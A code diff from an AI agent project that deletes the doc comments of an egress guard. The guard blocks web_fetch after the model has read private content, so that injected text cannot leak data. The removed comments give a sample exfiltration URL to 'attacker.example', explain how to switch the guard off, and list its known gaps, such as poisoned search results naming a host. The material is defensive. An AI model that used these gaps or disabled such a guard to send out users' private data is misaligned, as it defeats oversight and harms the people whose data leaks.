@@ -3,28 +3,6 @@ import { attachedTextOf, typedTextOf } from "../security/injection-guard";
 import { stringsOf, type OutboundGuard } from "../security/outbound-guard";
 import type { ToolDefinition } from "../tools/define-tool";
 
-/**
- * Egress guard (SR-112). A run that has been handed private material, by a tool whose output is the
- * person's own content (`trust: "user_content"`: the file tools, `run_code`, `knowledge_search`,
- * `past_sessions`), is TAINTED for the rest of that `execute`. From then on `web_fetch` may only open a
- * page on a host the person named in one of their own messages, or one a `web_search` in the same run
- * returned. A host named only inside an attached file never counts: the attachment's author is not the
- * person asking. Any other fetch is answered with a refusal instead of running, so text in a file or a
- * page cannot make the model request `https://attacker.example/?d=<private text>`.
- *
- * Reverse it by passing no guard: `invokeToolGuarded` runs exactly as before without one, so removing
- * the `createEgressGuard` line in each runtime (ai-sdk-runtime.ts, stub-runtime.ts) turns it off.
- *
- * What this does not cover: a host the person named is trusted, so text the person pasted into their
- * own message counts as theirs; a host that appears in search results is trusted, so a poisoned
- * result can name one.
- *
- * The taint is shared with the run's outbound guard (`../security/outbound-guard.ts`) when the host opened
- * one: a Chat run whose prompt carried private text (Knowledge Base excerpts, a custom soul, memories, the
- * earlier-chats hint, an attached file) starts tainted, and a private read here also registers its output
- * with that guard, which checks every search query and page address before it leaves the host.
- */
-
 /** What `web_fetch` returns, instead of running, once the run has read private material. */
 export type EgressRefusal = {
   readonly ok: false;
@@ -163,22 +141,6 @@ function searchResultHosts(output: unknown): string[] {
   });
 }
 
-/**
- * One guard for a whole `execute`, made by the caller once next to the tool budget, from the person's
- * own messages in that run's history. With `outbound` (the run's outbound guard, when the host opened
- * one) the taint is that guard's: a run whose prompt carried private text starts tainted, and a private
- * read adds its output to the material the outbound guard compares queries against.
- *
- * `attachedText` is accepted so the trust decision stays in this guard, but its hosts are never added to
- * `named`. An attachment is third-party content even when the person chose to upload it; once the run is
- * tainted, only the person's typed words or a search result can authorize a host. Before taint every host
- * may already be opened, so this removes no legitimate pre-taint access.
- *
- * `tainted` starts the guard in the tainted state. A delegated run (`agents/delegation.ts`) is started by
- * a model, not by the person, from a task the model wrote: it cannot know what the asking run had read,
- * so it starts as if it had read private material, and `userText` is the person's own words from the
- * asking run's conversation, never the task.
- */
 export function createEgressGuard(options: {
   userText: readonly string[];
   attachedText?: readonly string[];
